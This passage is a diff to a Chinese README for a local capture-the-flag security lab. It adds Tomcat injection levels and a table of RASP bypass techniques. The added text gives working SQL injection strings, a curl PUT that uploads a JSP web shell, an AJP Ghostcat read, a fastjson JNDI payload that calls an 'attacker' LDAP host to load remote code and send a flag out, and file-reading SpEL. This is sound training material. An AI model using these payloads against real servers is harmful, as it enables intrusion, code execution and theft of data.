@@ -32,6 +32,7 @@ Kerberos（黄金 / 白银票据）→ Log4Shell（组件漏洞）。Java 内存
 | JWT | L2 | `FLAG{jwt_l2_alg_none_bypass}` | `/flag_l2` |
 | JWT | L3 | `FLAG{jwt_l3_rs256_to_hs256_confusion}` | `/flag_l3` |
 | JWT | L4 | `FLAG{jwt_l4_kid_path_traversal}` | `/flag_l4` |
+| RASP 绕过 | L1~L8 | `FLAG{rasp_lN_hook_bypassed}` | rasp-bypass 容器 `/flag_lN` |
 | 沙箱逃逸 | L1（Node vm） | `FLAG{sandbox_escape_node_vm_1a2b}` | sbox-web `/flag_l1` |
 | 沙箱逃逸 | L2（Python 黑名单） | `FLAG{sandbox_escape_py_blacklist_3c4d}` | sbox-web `/flag_l2` |
 | 沙箱逃逸 | L3（pickle 白名单） | `FLAG{sandbox_escape_pickle_attr_5e6f}` | sbox-web `/flag_l3` |
@@ -55,6 +56,11 @@ Kerberos（黄金 / 白银票据）→ Log4Shell（组件漏洞）。Java 内存
 | Log4Shell | L1 `${env:}` 外带 | `FLAG{log4shell_env_lookup_oob_7d2a}` | log4shell `/flags/l1.flag` |
 | Log4Shell | L2 远程 codebase RCE | `FLAG{log4shell_jndi_codebase_rce_b41e}` | log4shell `/flags/l2.flag` |
 | Log4Shell | L3 关键字绕过 | `FLAG{log4shell_lookup_obfuscation_9c73}` | log4shell `/flags/l3.flag` |
+| Tomcat 注入 | L1 JDBC 拼接 SQLi | `SECLAB{SQL1_JDBC_CONCAT_PWNED}` | 容器 `/flag_l1` + MySQL `users.secret` |
+| Tomcat 注入 | L2 PUT 写 shell（12615） | `SECLAB{PUT_SLASH_BYPASS_12615}` | 容器 `/flag_l2` |
+| Tomcat 注入 | L3 Ghostcat（1938） | `SECLAB{GHOSTCAT_AJP_1938_READ}` | `WEB-INF/web.xml` 的 description |
+| Tomcat 注入 | L4 fastjson JNDI | `SECLAB{FASTJSON_1224_JNDI_RCE}` | 容器 `/flag_l4`，外带到 attacker |
+| Tomcat 注入 | L5 SpEL `T()` 逃逸 | `SECLAB{SPEL_T_RUNTIME_ESCAPE}` | 容器 `/flag_l5` |
 
 DVWA、webshell-hunt、ARP、Java 内存马没有 flag：
 DVWA 是 18 个模块的练习场，webshell-hunt 的目标是「找齐 9 处后门」，
@@ -761,6 +767,62 @@ DN 里带上 flag，`curl http://127.0.0.1:19089/events` 可读到。不 RCE。
 
 `python3 log4shell/poc/verify.py` 一键回归全部四关；逐层原理、踩坑与
 错误结论反证在 `log4shell/Log4Shell-练习手册.md`。
+
+---
+
+## 十三C、Tomcat 注入（19200~19202，独立启动）
+
+先 `./tomcat-injection/up.sh`，五关在一个 Tomcat 8.5.19 上。
+
+**L1 JDBC 拼接 SQLi** — `/sqli?id=1` 里 id 直接拼进 SQL。
+`?id=-1 union select 1,2,3,database()` 回显库名，`?id=-1 union select
+1,2,3,secret from users` 取出 `SECLAB{SQL1_JDBC_CONCAT_PWNED}`。
+字符型入口是 `?name=`，`mode=error` 打开报错回显，`mode=blind` 只给布尔信号。
+源码末尾给了 PreparedStatement 的修复对照。
+
+**L2 PUT 写 shell（CVE-2017-12615）** — 关键是 `conf/web.xml` 里
+DefaultServlet 的 `readonly=false` 加上尾斜杠绕过：
+`curl -X PUT --data-binary @shell.jsp 'http://127.0.0.1:19200/shell.jsp/'`
+返回 201，文件落到 `webapps/ROOT/shell.jsp`，访问它带 `?f=/flag_l2` 读 flag。
+注意首页不能映射到 `/`，否则 PUT 会被自己的 Servlet 接走返回 405。
+
+**L3 Ghostcat（CVE-2020-1938）** — `python3 tomcat-injection/poc/ghostcat.py`
+手拼 AJP13 的 forward_request，带 `javax.servlet.include.*` 属性读
+`WEB-INF/web.xml`，flag 埋在 `<description>` 里。两个坑：
+一是 AJP 首个包要用 `0x1234` 握手、之后才认 `0x4142`；
+二是常见请求头要编码成 `0xA0+code` 两字节，不是单字节。
+
+**L4 fastjson 1.2.24 JNDI** — `POST /fastjson` 发
+`{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker:1389/L4","autoCommit":true}`。
+JdbcRowSetImpl 的 setter 触发 JNDI lookup，attacker 返回 javaNamingReference
+指向 HTTP codebase，Tomcat 下载 L4.class 并执行静态块读 `/flag_l4` 外带。
+`curl -s http://127.0.0.1:19202/events` 能看到 bind→search→codebase→collect
+完整事件链。需要 `-Dcom.sun.jndi.ldap.object.trustURLCodebase=true` 还原 JDK 8u191 前的环境。
+
+**L5 SpEL 逃逸** — `/spel?expr=1+2*3` 正常算 7；
+`expr=new String(T(java.nio.file.Files).readAllBytes(T(java.nio.file.Paths).get('/flag_l5')))`
+直接读文件。修复是用 `SimpleEvaluationContext.forReadOnlyDataBinding()` 禁掉 `T()`。
+
+---
+
+## 十三B、RASP 绕过（18901~18908）
+
+真 Java Agent（premain + ASM 字节码插桩）实现的 RASP，8 个独立 JVM 各带不同 hook 配置。
+每关都用「直连被拦 / 绕过成功」两步实证。flag 格式统一为 `FLAG{rasp_lN_hook_bypassed}`。
+
+| 关卡 | RASP 配置 | 直连（被拦） | 绕过（成功） |
+|---|---|---|---|
+| L1 | 只 hook `Runtime.exec` | `api=runtime` | `api=processbuilder` 等价 API |
+| L2 | + `ProcessBuilder.start` | `api=runtime` | `api=reflect` 反射 UNIXProcess 构造器 |
+| L3 | + UNIXProcess/ProcessImpl 构造器 | `api=runtime` | `api=unsafe` Unsafe.allocateInstance + native forkAndExec |
+| L4 | 全 hook，但只查请求线程 | `api=runtime` | `api=thread` 子线程丢上下文 |
+| L5 | 全 hook + 调用者包检查 | `api=runtime` | `api=script` Nashorn 脚本引擎 |
+| L6 | 只 hook `FileInputStream` | `/read api=fileinputstream` | `api=nio` / `api=randomaccess` |
+| L7 | 全 hook + 调用栈检查 | `api=runtime` | `api=jni` native popen |
+| L8 | 全 hook，但管理端口 9998 无鉴权 | `api=runtime` | SSRF `/fetch?url=http://127.0.0.1:9998/disable` 后任意执行 |
+
+一键验证：`cd rasp-bypass && python3 poc/rasp_exp.py`（8/8）。
+绕过手法的原理与踩坑记录见 `rasp-bypass/README.md`。
 
 ---
 
